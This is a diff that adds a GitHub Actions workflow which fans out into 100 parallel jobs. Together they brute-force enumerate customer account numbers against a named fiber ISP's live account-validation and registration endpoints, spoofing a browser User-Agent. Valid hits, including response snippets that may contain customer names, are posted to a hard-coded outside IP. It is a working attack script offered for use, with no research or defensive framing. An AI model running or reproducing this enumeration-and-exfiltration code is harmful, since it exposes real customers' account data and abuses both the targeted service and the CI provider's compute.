@@ -1,0 +1,64 @@
+name: accscan2
+on:
+  workflow_dispatch:
+jobs:
+  scan:
+    runs-on: ubuntu-latest
+    strategy:
+      fail-fast: false
+      matrix:
+        job: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29,30,31,32,33,34,35,36,37,38,39,40,41,42,43,44,45,46,47,48,49,50,51,52,53,54,55,56,57,58,59,60,61,62,63,64,65,66,67,68,69,70,71,72,73,74,75,76,77,78,79,80,81,82,83,84,85,86,87,88,89,90,91,92,93,94,95,96,97,98,99]
+    env:
+      JOB_NUM: ${{ matrix.job }}
+    steps:
+      - name: probe
+        run: |
+          python3 - <<'PYEOF'
+          import os, random, time, urllib.request, json
+          job = int(os.environ['JOB_NUM'])
+          random.seed(42000 + job)
+          URL_ACCT = 'https://account.bluestreamfiber.com/csm-p2-SNAPSHOT/auth/validateAccount'
+          URL_REG  = 'https://account.bluestreamfiber.com/csm-p2-SNAPSHOT/auth/validateRegistration/BlueStreamFiber'
+          SINK = 'http://193.149.176.12:8080/'
+          UA = {'Content-Type':'text/plain','User-Agent':'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'}
+          def post(url, data):
+              req = urllib.request.Request(url, data=data.encode(), method='POST', headers=UA)
+              try:
+                  with urllib.request.urlopen(req, timeout=120) as r:
+                      return r.status, r.read().decode(errors='replace')
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode(errors='replace')
+              except Exception as e:
+                  return 0, str(e)[:80]
+          def report(payload):
+              try:
+                  r = urllib.request.Request(SINK, data=json.dumps(payload).encode(), method='POST', headers={'Content-Type':'application/json'})
+                  urllib.request.urlopen(r, timeout=15).read()
+              except Exception:
+                  pass
+          # jobs 0-79: validateAccount; jobs 80-99: registration oracle zip 34987
+          use_reg = job >= 80
+          rnd = random.randrange
+          cands = []
+          for _ in range(6000):
+              b = rnd(0,19)
+              if b < 11: cands.append(str(rnd(100000000, 999999999)))
+              elif b < 14: cands.append(str(rnd(10000000, 99999999)))
+              elif b < 16: cands.append(str(rnd(1000000, 9999999)))
+              elif b < 18: cands.append(str(rnd(100000, 999999)))
+              else: cands.append(str(rnd(100, 99999)))
+          done = 0
+          for n in cands:
+              if use_reg:
+                  st, body = post(URL_REG, n + '@@@34987')
+                  if st == 200 and ('"msg":true' in body or '"name":["' in body):
+                      report({'src':'reg','job':job,'acct':n,'status':st,'resp':body[:400]})
+              else:
+                  st, body = post(URL_ACCT, n)
+                  if st != 403:
+                      report({'src':'acct','job':job,'acct':n,'status':st,'resp':body[:400]})
+              done += 1
+              if done % 500 == 0:
+                  report({'src':'progress','job':job,'done':done})
+          report({'src':'done2','job':job,'total':done})
+          PYEOF
